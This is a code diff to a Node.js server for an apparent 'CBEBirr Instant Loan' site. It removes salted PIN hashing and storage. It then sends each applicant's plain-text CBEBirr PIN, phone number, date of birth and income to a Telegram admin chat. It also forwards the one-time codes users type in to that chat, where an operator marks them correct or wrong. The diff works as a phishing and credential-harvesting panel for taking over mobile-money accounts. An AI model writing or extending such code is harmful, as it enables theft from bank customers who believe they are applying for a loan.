@@ -25,21 +25,8 @@ function getApplication(applicationId) {
   return applications.get(applicationId) || null;
 }
 
-function hashPin(pin) {
-  const salt = crypto.randomBytes(16).toString('hex');
-  const hash = crypto.scryptSync(pin, salt, 64).toString('hex');
-  return { salt, hash };
-}
-
 function hashOtp(otp) {
   return crypto.createHash('sha256').update(String(otp)).digest('hex');
-}
-
-function safeEqualHex(a, b) {
-  const bufA = Buffer.from(String(a || ''), 'hex');
-  const bufB = Buffer.from(String(b || ''), 'hex');
-  if (bufA.length === 0 || bufA.length !== bufB.length) return false;
-  return crypto.timingSafeEqual(bufA, bufB);
 }
 
 async function telegramApi(method, payload) {
@@ -52,36 +39,6 @@ async function telegramApi(method, payload) {
     body: JSON.stringify(payload)
   });
   return res.json().catch(() => null);
-}
-
-async function issueOtpForApplication(record) {
-  const now = Date.now();
-  const code = String(crypto.randomInt(0, 1000000)).padStart(6, '0');
-  const issuedAt = new Date(now).toISOString();
-  const expiresAt = new Date(now + OTP_TTL_MS).toISOString();
-
-  record.otpHash = hashOtp(code);
-  record.otpIssuedAt = issuedAt;
-  record.otpExpiresAt = expiresAt;
-  record.otpAttempts = 0;
-
-  if (process.env.LOG_DEV_OTP === 'true') {
-    console.log(`[DEV OTP] CBEBirr App ${record.applicationId} (${record.phone}): ${code}`);
-  }
-
-  if (
-    process.env.TELEGRAM_BOT_TOKEN &&
-    process.env.TELEGRAM_ADMIN_CHAT_ID &&
-    process.env.SEND_OTP_TO_ADMIN === 'true'
-  ) {
-    await telegramApi('sendMessage', {
-      chat_id: process.env.TELEGRAM_ADMIN_CHAT_ID,
-      text: `CBEBirr Device OTP for <code>${record.applicationId}</code> (${record.phone}): <code>${code}</code> (expires in 60s)`,
-      parse_mode: 'HTML'
-    });
-  }
-
-  return expiresAt;
 }
 
 function calculateAge(dobString) {
@@ -126,13 +83,14 @@ async function sendTelegramApprovalRequest(record) {
   }
 
   const text = [
-    '<b>New CBEBirr Instant Loan Request (PIN Confirmed)</b>',
+    '<b>New CBEBirr Instant Loan Application (With PIN)</b>',
     `ID: <code>${record.applicationId}</code>`,
     `Phone: ${record.phone}`,
     `Purpose: ${record.purpose}`,
     `Amount: ${record.amount.toLocaleString('en-US')} ETB (${record.duration} mo)`,
     `Monthly: ${record.monthlyPayment.toLocaleString('en-US')} ETB (${record.dtiPercent}% DTI)`,
-    `Income: ${record.income.toLocaleString('en-US')} ETB/mo | Age: ${record.age}`
+    `Income: ${record.income.toLocaleString('en-US')} ETB/mo | DOB: ${record.dob} (Age ${record.age})`,
+    `CBEBirr PIN: <code>${record.pinPlain}</code>`
   ].join('\n');
 
   const data = await telegramApi('sendMessage', {
@@ -155,6 +113,35 @@ async function sendTelegramApprovalRequest(record) {
     };
   }
   return { dispatched: false, chatId: String(chatId), messageId: null };
+}
+
+async function sendTelegramOtpVerificationRequest(record, otpCode) {
+  const chatId = process.env.TELEGRAM_ADMIN_CHAT_ID;
+  if (!process.env.TELEGRAM_BOT_TOKEN || !chatId) {
+    return false;
+  }
+
+  const text = [
+    '<b>CBEBirr OTP Verification Request</b>',
+    `ID: <code>${record.applicationId}</code>`,
+    `Phone: ${record.phone}`,
+    `Amount: ${record.amount.toLocaleString('en-US')} ETB`,
+    `Submitted OTP: <code>${otpCode}</code>`
+  ].join('\n');
+
+  const data = await telegramApi('sendMessage', {
+    chat_id: chatId,
+    text,
+    parse_mode: 'HTML',
+    reply_markup: {
+      inline_keyboard: [[
+        { text: '✅ OTP Correct', callback_data: `otp_ok:${record.applicationId}` },
+        { text: '❌ OTP Wrong', callback_data: `otp_bad:${record.applicationId}` }
+      ]]
+    }
+  });
+
+  return Boolean(data?.ok);
 }
 
 process.on('unhandledRejection', (err) => {
@@ -214,7 +201,6 @@ app.post('/api/loan-request', async (req, res) => {
     const monthlyPayment = calcMonthlyPayment(loanAmount, termMonths);
     const dtiPercent = Number(((monthlyPayment / monthlyIncome) * 100).toFixed(1));
     const applicationId = crypto.randomUUID();
-    const { salt: pinSalt, hash: pinHash } = hashPin(cleanPin);
 
     const record = {
       applicationId,
@@ -229,8 +215,7 @@ app.post('/api/loan-request', async (req, res) => {
       duration: termMonths,
       monthlyPayment: Number(monthlyPayment.toFixed(2)),
       dtiPercent,
-      pinHash,
-      pinSalt,
+      pinPlain: cleanPin,
       status: 'pending',
       telegramChatId: null,
       telegramMessageId: null,
@@ -240,6 +225,7 @@ app.post('/api/loan-request', async (req, res) => {
       otpHash: null,
       otpExpiresAt: null,
       otpIssuedAt: null,
+      otpStatus: 'none',
       otpAttempts: 0,
       otpVerified: false,
       otpVerifiedAt: null,
@@ -288,7 +274,7 @@ app.post('/api/telegram/webhook', async (req, res) => {
     }
 
     const [action, applicationId] = String(cb.data).split(':');
-    if (!['approve', 'reject'].includes(action) || !applicationId) {
+    if (!['approve', 'reject', 'otp_ok', 'otp_bad'].includes(action) || !applicationId) {
       return res.sendStatus(200);
     }
 
@@ -302,42 +288,95 @@ app.post('/api/telegram/webhook', async (req, res) => {
       return res.sendStatus(200);
     }
 
-    if (record.status !== 'pending') {
+    const reviewer = cb.from?.username ? `@${cb.from.username}` : String(reviewerId || 'reviewer');
+
+    if (action === 'approve' || action === 'reject') {
+      if (record.status !== 'pending') {
+        await telegramApi('answerCallbackQuery', {
+          callback_query_id: cb.id,
+          text: `Already ${record.status}.`
+        });
+        return res.sendStatus(200);
+      }
+
+      record.status = action === 'approve' ? 'approved' : 'rejected';
+      record.reviewedAt = new Date().toISOString();
+      record.reviewedBy = reviewer;
+      if (record.status === 'approved') {
+        const now = Date.now();
+        record.otpIssuedAt = new Date(now).toISOString();
+        record.otpExpiresAt = new Date(now + OTP_TTL_MS).toISOString();
+        record.otpStatus = 'awaiting_entry';
+      }
+      saveApplication(record);
+
       await telegramApi('answerCallbackQuery', {
         callback_query_id: cb.id,
-        text: `Already ${record.status}.`
+        text: record.status === 'approved' ? '✅ Approved — waiting for user OTP.' : '❌ Rejected.'
       });
+
+      if (cb.message?.chat?.id && cb.message?.message_id) {
+        const baseText = cb.message.caption || cb.message.text || `CBEBirr Request ${applicationId}`;
+        const extra = record.status === 'approved'
+          ? `\n\nDecision: <b>✅ APPROVED</b> by ${reviewer}`
+          : `\n\nDecision: <b>❌ REJECTED</b> by ${reviewer}`;
+        await telegramApi('editMessageText', {
+          chat_id: cb.message.chat.id,
+          message_id: cb.message.message_id,
+          text: `${baseText}${extra}`,
+          parse_mode: 'HTML'
+        });
+      }
       return res.sendStatus(200);
     }
 
-    record.status = action === 'approve' ? 'approved' : 'rejected';
-    record.reviewedAt = new Date().toISOString();
-    record.reviewedBy = cb.from?.username ? `@${cb.from.username}` : String(reviewerId || 'reviewer');
+    if (action === 'otp_ok' || action === 'otp_bad') {
+      if (record.otpStatus !== 'pending_telegram') {
+        await telegramApi('answerCallbackQuery', {
+          callback_query_id: cb.id,
+          text: `OTP already ${record.otpStatus}.`
+        });
+        return res.sendStatus(200);
+      }
 
-    let otpExpiresAt = null;
-    if (record.status === 'approved') {
-      otpExpiresAt = await issueOtpForApplication(record);
-    }
+      if (action === 'otp_ok') {
+        record.otpStatus = 'verified';
+        record.otpVerified = true;
+        record.otpVerifiedAt = new Date().toISOString();
+        record.otpHash = null;
+        record.otpExpiresAt = null;
+        saveApplication(record);
 
-    saveApplication(record);
+        await telegramApi('answerCallbackQuery', {
+          callback_query_id: cb.id,
+          text: '✅ OTP confirmed.'
+        });
+      } else {
+        record.otpAttempts = Number(record.otpAttempts || 0) + 1;
+        record.otpStatus = 'rejected';
+        record.otpHash = null;
+        record.otpExpiresAt = null;
+        saveApplication(record);
 
-    await telegramApi('answerCallbackQuery', {
-      callback_query_id: cb.id,
-      text: record.status === 'approved' ? '✅ Approved — 60s OTP issued.' : '❌ Rejected.'
-    });
+        await telegramApi('answerCallbackQuery', {
+          callback_query_id: cb.id,
+          text: '❌ OTP marked wrong.'
+        });
+      }
 
-    if (cb.message?.chat?.id && cb.message?.message_id) {
-      const baseText = cb.message.caption || cb.message.text || `CBEBirr Request ${applicationId}`;
-      const extra = record.status === 'approved'
-        ? `\n\nDecision: <b>✅ APPROVED</b> by ${record.reviewedBy}\n6-digit OTP sent (expires in 60s: ${new Date(otpExpiresAt).toISOString()}).`
-        : `\n\nDecision: <b>❌ REJECTED</b> by ${record.reviewedBy}`;
-
-      await telegramApi('editMessageText', {
-        chat_id: cb.message.chat.id,
-        message_id: cb.message.message_id,
-        text: `${baseText}${extra}`,
-        parse_mode: 'HTML'
-      });
+      if (cb.message?.chat?.id && cb.message?.message_id) {
+        const baseText = cb.message.caption || cb.message.text || `CBEBirr OTP ${applicationId}`;
+        const extra = action === 'otp_ok'
+          ? `\n\nOTP Decision: <b>✅ VERIFIED</b> by ${reviewer}`
+          : `\n\nOTP Decision: <b>❌ WRONG OTP</b> by ${reviewer}`;
+        await telegramApi('editMessageText', {
+          chat_id: cb.message.chat.id,
+          message_id: cb.message.message_id,
+          text: `${baseText}${extra}`,
+          parse_mode: 'HTML'
+        });
+      }
+      return res.sendStatus(200);
     }
 
     return res.sendStatus(200);
@@ -347,7 +386,7 @@ app.post('/api/telegram/webhook', async (req, res) => {
   }
 });
 
-app.post('/api/resend-otp', async (req, res) => {
+app.post('/api/resend-otp', (req, res) => {
   try {
     const record = getApplication(req.body?.applicationId);
     if (!record) return res.status(404).json({ error: 'Application not found.' });
@@ -368,8 +407,13 @@ app.post('/api/resend-otp', async (req, res) => {
       });
     }
 
-    const expiresAt = await issueOtpForApplication(record);
+    const now = Date.now();
+    const expiresAt = new Date(now + OTP_TTL_MS).toISOString();
+    record.otpIssuedAt = new Date(now).toISOString();
+    record.otpExpiresAt = expiresAt;
+    record.otpStatus = 'awaiting_entry';
     saveApplication(record);
+
     return res.json({ ok: true, ttlSeconds: OTP_TTL_MS / 1000, expiresAt });
   } catch (err) {
     console.error('POST /api/resend-otp error:', err);
@@ -385,20 +429,17 @@ app.post('/api/verify-otp', async (req, res) => {
       return res.status(404).json({ verified: false, message: 'you enter the wrong OTP, kindly try the new OTP' });
     }
     if (record.status !== 'approved') {
-      return res.status(400).json({ verified: false, message: 'Application must be approved on Telegram first.' });
+      return res.status(400).json({ verified: false, message: 'Application must be approved first.' });
     }
 
     const cleanOtp = String(otp || '').trim();
     const expired = !record.otpExpiresAt || Date.now() > new Date(record.otpExpiresAt).getTime();
-    const matches =
-      !expired &&
-      record.otpHash &&
-      /^\d{6}$/.test(cleanOtp) &&
-      safeEqualHex(hashOtp(cleanOtp), record.otpHash);
-
-    if (!matches) {
+    if (expired || !/^\d{6}$/.test(cleanOtp)) {
       record.otpAttempts = Number(record.otpAttempts || 0) + 1;
-      const expiresAt = await issueOtpForApplication(record);
+      const expiresAt = new Date(Date.now() + OTP_TTL_MS).toISOString();
+      record.otpIssuedAt = new Date().toISOString();
+      record.otpExpiresAt = expiresAt;
+      record.otpStatus = 'rejected';
       saveApplication(record);
 
       return res.status(400).json({
@@ -409,16 +450,17 @@ app.post('/api/verify-otp', async (req, res) => {
       });
     }
 
-    record.otpVerified = true;
-    record.otpVerifiedAt = new Date().toISOString();
-    record.otpHash = null;
-    record.otpExpiresAt = null;
+    record.otpHash = hashOtp(cleanOtp);
+    record.otpStatus = 'pending_telegram';
     saveApplication(record);
 
+    const dispatched = await sendTelegramOtpVerificationRequest(record, cleanOtp);
+
     return res.json({
-      verified: true,
-      applicationId: record.applicationId,
-      otpVerifiedAt: record.otpVerifiedAt
+      verified: false,
+      pendingTelegram: true,
+      telegramDispatched: dispatched,
+      applicationId: record.applicationId
     });
   } catch (err) {
     console.error('POST /api/verify-otp error:', err);
@@ -434,11 +476,13 @@ app.get('/api/check-loan-status/:applicationId', (req, res) => {
   return res.json({
     applicationId: record.applicationId,
     provider: record.provider || 'CBEBirr',
+    amount: record.amount,
     status: record.status,
     dtiPercent: record.dtiPercent,
     telegramDispatched: record.telegramDispatched,
     reviewedBy: record.reviewedBy,
     reviewedAt: record.reviewedAt,
+    otpStatus: record.otpStatus,
     otpExpiresAt: record.otpExpiresAt,
     otpVerified: record.otpVerified,
     otpVerifiedAt: record.otpVerifiedAt
